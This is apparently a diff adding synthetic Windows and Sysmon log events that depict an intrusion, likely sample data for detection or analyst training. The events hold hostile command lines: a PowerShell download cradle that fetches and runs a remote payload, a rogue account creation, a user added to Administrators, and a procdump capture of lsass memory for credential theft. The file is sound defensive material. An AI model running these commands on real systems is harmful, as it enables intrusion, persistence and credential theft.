@@ -1,0 +1,92 @@
+[
+  {
+    "event_id": 4625,
+    "source_type": "WindowsSecurity",
+    "channel": "Security",
+    "hostname": "WIN-DC-01",
+    "username": "admin_ops",
+    "source_ip": "185.220.101.47",
+    "logon_type": 10,
+    "status": "failure",
+    "severity": "high",
+    "description": "An account failed to log on (SubStatus 0xC000006A - Bad Password) via RDP"
+  },
+  {
+    "event_id": 4624,
+    "source_type": "WindowsSecurity",
+    "channel": "Security",
+    "hostname": "WIN-DC-01",
+    "username": "admin_ops",
+    "source_ip": "185.220.101.47",
+    "logon_type": 10,
+    "status": "success",
+    "severity": "critical",
+    "description": "Successful RDP logon following repeated authentication failures"
+  },
+  {
+    "event_id": 1,
+    "source_type": "Sysmon",
+    "channel": "Microsoft-Windows-Sysmon/Operational",
+    "hostname": "WIN-WKSTN-04",
+    "username": "j.miller",
+    "source_ip": "10.10.20.44",
+    "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "parent_process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "command_line": "powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+    "status": "warning",
+    "severity": "critical",
+    "description": "Sysmon Process Create: Encoded hidden PowerShell spawned by WINWORD.EXE"
+  },
+  {
+    "event_id": 4104,
+    "source_type": "PowerShell",
+    "channel": "Microsoft-Windows-PowerShell/Operational",
+    "hostname": "WIN-WKSTN-04",
+    "username": "j.miller",
+    "source_ip": "91.240.118.172",
+    "process_name": "powershell.exe",
+    "command_line": "IEX (New-Object Net.WebClient).DownloadString('http://cdn-update-telemetry.xyz/payload.ps1')",
+    "status": "warning",
+    "severity": "critical",
+    "description": "PowerShell ScriptBlock Logging captured remote download cradle"
+  },
+  {
+    "event_id": 4732,
+    "source_type": "WindowsSecurity",
+    "channel": "Security",
+    "hostname": "WIN-SQL-01",
+    "username": "j.miller",
+    "source_ip": "10.10.20.44",
+    "process_name": "net.exe",
+    "command_line": "net localgroup Administrators j.miller /add",
+    "status": "warning",
+    "severity": "critical",
+    "description": "User j.miller added to privileged local group Administrators"
+  },
+  {
+    "event_id": 4720,
+    "source_type": "WindowsSecurity",
+    "channel": "Security",
+    "hostname": "WIN-DC-01",
+    "username": "svc_shadow",
+    "source_ip": "185.220.101.47",
+    "process_name": "net1.exe",
+    "command_line": "net user svc_shadow /add",
+    "status": "warning",
+    "severity": "high",
+    "description": "Unauthorized user account created on Domain Controller"
+  },
+  {
+    "event_id": 10,
+    "source_type": "Sysmon",
+    "channel": "Microsoft-Windows-Sysmon/Operational",
+    "hostname": "WIN-SQL-01",
+    "username": "j.miller",
+    "source_ip": "10.10.20.44",
+    "process_name": "C:\\Users\\Public\\procdump64.exe",
+    "command_line": "procdump64.exe -accepteula -ma lsass.exe C:\\Users\\Public\\lsass.dmp",
+    "status": "warning",
+    "severity": "critical",
+    "description": "Sysmon ProcessAccessed: Memory read access targeting lsass.exe"
+  }
+]
